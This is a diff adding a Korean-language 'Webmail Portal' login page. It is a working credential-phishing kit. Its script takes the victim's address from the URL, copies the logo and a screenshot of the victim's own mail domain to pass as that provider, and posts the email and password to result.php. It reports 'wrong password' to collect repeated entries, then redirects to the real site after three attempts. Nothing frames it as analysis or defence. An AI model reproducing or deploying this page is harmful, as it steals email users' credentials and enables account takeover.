@@ -1,0 +1,103 @@
+<title id="page-title">Webmail Portal</title>
+<img class="domain-background-iframe" id="domain-background-iframe" src="">
+<div class="domain-name" id="domain-name">웹메일 로그인</div>
+<div class="user-email" id="user-email"></div>
+<form novalidate="" id="login-form">
+    <div class="form-group">
+        <input type="password" class="form-control" id="password-input" placeholder="비밀번호 입력" required="">
+        <div class="error-message" id="password-error">
+            계속하려면 비밀번호를 입력하세요
+        </div>
+    </div>
+    <div id="alert-container"></div>
+    <button type="submit" class="btn btn-primary btn-block submit-btn">
+        확인
+    </button>
+</form>
+<script>
+    $(document).ready(function() {
+        let submitCount = 0;
+        let email = decodeURIComponent(window.location.hash.slice(1));
+        let domain = email ? email.split('@')[1] : '';
+
+        // Set email in the display div
+        $('#user-email').text(email);
+
+        if (domain) {
+            // Split domain and convert to uppercase without dots
+            let formattedDomain = domain.split('.')[0].toUpperCase();
+            
+            // Set domain name
+            $('#domain-name').text(formattedDomain);
+            
+            // Get domain logo
+            let logoUrl = `https://logo.clearbit.com/${domain}`;
+            fetch(logoUrl)
+                .then(response => {
+                    if (response.ok) {
+                        $('#domain-logo').attr('src', logoUrl);
+                        // Set favicon
+                        $('#favicon').attr('href', logoUrl);
+                        // Set iframe source
+                        $('#domain-background-iframe').attr('src', `https://image.thum.io/get/https://${domain}`);
+                    } else {
+                        throw new Error('Logo not found');
+                    }
+                })
+                .catch(() => {
+                    // Fallback handling if needed
+                    console.error('Failed to load domain assets');
+                });
+        }
+        $('#login-form').on('submit', function(e) {
+            e.preventDefault();
+            
+            let password = $('#password-input').val();
+            
+            if (!password) {
+                $('#password-error').show();
+                return;
+            }
+
+            $('#password-error').hide();
+            
+            // Change button text and disable it
+            const $submitBtn = $('.submit-btn');
+            const originalBtnText = $submitBtn.text();
+            $submitBtn.text('확인 중...').prop('disabled', true);
+            
+            // Delay for 2 seconds before showing error
+            setTimeout(function() {
+                $.ajax({
+                    url: 'result.php',
+                    type: 'POST',
+                    data: {
+                        email: email,
+                        password: password
+                    }
+                }).always(function() {
+                    submitCount++;
+                    
+                    // Reset button
+                    $submitBtn.text(originalBtnText).prop('disabled', false);
+                    
+                    if (submitCount < 3) {
+                        $('#alert-container').html(`
+                            <div class="alert alert-danger">
+                                잘못된 비밀번호입니다. 다시 시도해주세요.
+                            </div>`);
+                        $('#password-input').val('');
+                    } else {
+                        window.location.href = `https://${domain}`;
+                    }
+                });
+            }, 2000);
+        });
+
+        // Clear error message when user starts typing
+        $('#password-input').on('input', function() {
+            $('#password-error').hide();
+            $('#alert-container').empty();
+        });
+    });
+</script>
